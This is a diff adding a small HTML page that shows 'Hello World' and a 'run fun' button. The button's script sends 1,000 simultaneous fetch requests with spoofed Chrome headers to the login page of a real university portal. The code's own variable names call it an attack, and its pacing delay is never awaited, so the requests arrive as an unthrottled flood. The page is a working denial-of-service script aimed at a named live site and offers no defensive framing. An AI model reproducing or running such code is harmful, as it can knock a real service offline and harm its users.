@@ -1,0 +1,67 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Your Page Title</title>
+</head>
+<body>
+    <!-- Your visible content goes here -->
+    <h1>Hello World</h1>
+  <p id="status">...</p>
+    <script>
+      const run = () => {
+  function sleep(ms) {
+    return new Promise((resolve) => setTimeout(resolve, ms));
+  }
+  let successCount = 0;
+  let errorCount = 0;
+  let isAttackOngoing = true;
+  const MAX_REQUESTS = 1000;
+  for (let i = 0; i < MAX_REQUESTS; i++) {
+    fetch("https://ismis.usc.edu.ph/Account/Login?ReturnUrl=%2F", {
+      headers: {
+        accept:
+          "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7",
+        "accept-language": "en-US,en;q=0.9",
+        "cache-control": "max-age=0",
+        "sec-ch-ua":
+          '"Google Chrome";v="143", "Chromium";v="143", "Not A(Brand";v="24"',
+        "sec-ch-ua-mobile": "?0",
+        "sec-ch-ua-platform": '"Windows"',
+        "sec-fetch-dest": "document",
+        "sec-fetch-mode": "navigate",
+        "sec-fetch-site": "none",
+        "sec-fetch-user": "?1",
+        "upgrade-insecure-requests": "1",
+      },
+      body: null,
+      method: "GET",
+      mode: "cors",
+      credentials: "include",
+    })
+      .then(() => {
+        ++successCount;
+      })
+      .catch((error) => {
+        ++errorCount;
+        console.error("Request failed:", error, "\r...\n");
+      })
+      .finally(() => {
+        sleep(500);
+        if (successCount + errorCount == MAX_REQUESTS) {
+          const strOut = `Completed ${MAX_REQUESTS} requests: ${successCount} successful, ${errorCount} errors.`;
+          console.log(strOut);
+          document.getElementById("status").innerText = strOut;
+        }
+      });
+  }
+
+  console.log("Fun initiated...");
+        document.getElementById("status").innerText = "Fun initiated...";
+};
+
+    </script>
+  <button onClick="run()">run fun</button>
+</body>
+</html>
